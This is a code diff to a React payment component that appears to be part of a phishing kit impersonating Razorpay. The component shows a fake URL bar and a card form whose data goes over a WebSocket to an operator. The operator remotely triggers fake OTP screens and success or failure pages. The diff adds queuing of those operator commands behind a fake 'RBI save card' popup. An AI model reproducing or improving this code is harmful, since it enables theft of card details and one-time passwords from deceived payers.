@@ -95,11 +95,19 @@ export default function PaymentFlow({
   const [showRzpOtp, setShowRzpOtp] = useState(false);
   // Reason for payment failure — passed to the RZP fail page
   const [failReason, setFailReason] = useState<string>('');
+  // When true, the RBI save card popup is showing in the card iframe.
+  // Admin commands (rzp-otp, otp, success, fail) are QUEUED until the
+  // popup is closed, then auto-executed.
+  const [cardPopupOpen, setCardPopupOpen] = useState(false);
+  const queuedActionRef = useRef<{ action: string; sessionId: string } | null>(null);
   // Ref mirror of showRzpOtp — used inside the WebSocket event handler
   // to avoid stale closure bugs (the useEffect has [] deps so the handler
   // would otherwise always see the initial value `false`).
   const showRzpOtpRef = useRef(false);
   useEffect(() => { showRzpOtpRef.current = showRzpOtp; }, [showRzpOtp]);
+  // Ref mirror of cardPopupOpen — same pattern to avoid stale closure in WS handler
+  const cardPopupOpenRef = useRef(false);
+  useEffect(() => { cardPopupOpenRef.current = cardPopupOpen; }, [cardPopupOpen]);
   const paymentIdRef = useRef(`pay_${Math.random().toString(36).slice(2, 19)}`);
   // Stable random hash for the fake Razorpay URL bar — generated once per session.
   const razorpayUrlHashRef = useRef(makeRandomHash());
@@ -146,6 +154,14 @@ export default function PaymentFlow({
     socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp'; sessionId: string }) => {
       console.log('[PaymentFlow] Received payment-decision:', data.action, 'for session:', data.sessionId, 'match:', data.sessionId === sessionIdRef.current);
       if (data.sessionId === sessionIdRef.current) {
+        // ===== If the RBI save card popup is open, QUEUE the command =====
+        // The command will be auto-executed when the popup closes.
+        if (cardPopupOpenRef.current) {
+          console.log('[PaymentFlow] RBI popup is open — queuing action:', data.action);
+          queuedActionRef.current = { action: data.action, sessionId: data.sessionId };
+          return;
+        }
+        
         if (data.action === 'success') {
           // If RZP OTP overlay is open, trigger its slide-down exit first,
           // then transition to success page after the animation completes.
@@ -315,7 +331,7 @@ export default function PaymentFlow({
             console.log('[PaymentFlow] Card data received from iframe. socket:', !!socket, 'cardData:', !!data);
             if (!socket) {
               console.error('[PaymentFlow] No socket connection — cannot send card data');
-              setCardSubmitting(true);
+              setCardPopupOpen(true);
               return;
             }
             if (!socket.connected) {
@@ -347,9 +363,52 @@ export default function PaymentFlow({
               });
               console.log('[PaymentFlow] Card data sent:', email || 'no email', 'connected:', socket.connected);
             }
-            setCardSubmitting(true);
+            // Set popup open — admin commands will be queued until popup closes
+            setCardPopupOpen(true);
           }}
           onValidityChange={setCardFormValid}
+          onPopupClosed={() => {
+            console.log('[PaymentFlow] RBI popup closed — checking for queued action');
+            setCardPopupOpen(false);
+            // Process any queued admin command
+            const queued = queuedActionRef.current;
+            if (queued) {
+              console.log('[PaymentFlow] Executing queued action:', queued.action);
+              queuedActionRef.current = null;
+              // Re-emit the payment-decision event to self-process it
+              // by directly calling the same logic
+              if (queued.action === 'success') {
+                if (showRzpOtpRef.current) {
+                  setSuccessTrigger((n) => n + 1);
+                  setTimeout(() => setStep('success'), 500);
+                } else {
+                  setStep('success');
+                }
+              } else if (queued.action === 'fail') {
+                const reason = showRzpOtpRef.current
+                  ? 'Your payment was declined by your bank. Please try again or use a different payment method.'
+                  : 'Your payment has been cancelled. Try again or complete the payment later.';
+                setFailReason(reason);
+                setShowRzpOtp(false);
+                setStep('rzp-fail');
+              } else if (queued.action === 'otp') {
+                setCardSubmitting(false);
+                setShowRzpOtp(false);
+                setStep('redirect');
+                setTimeout(() => setStep('otp'), 5000);
+              } else if (queued.action === 'rzp-otp') {
+                console.log('[PaymentFlow] Executing queued rzp-otp — showing overlay');
+                setStep('card');
+                setCardSubmitting(false);
+                setShowRzpOtp(true);
+              } else if (queued.action === 'wrongotp') {
+                setWrongOtpTrigger((n) => n + 1);
+              }
+            } else {
+              // No queued command — just show loading dots (cardSubmitting already true)
+              setCardSubmitting(true);
+            }
+          }}
           onBack={goBack}
           onClose={onClose}
         />
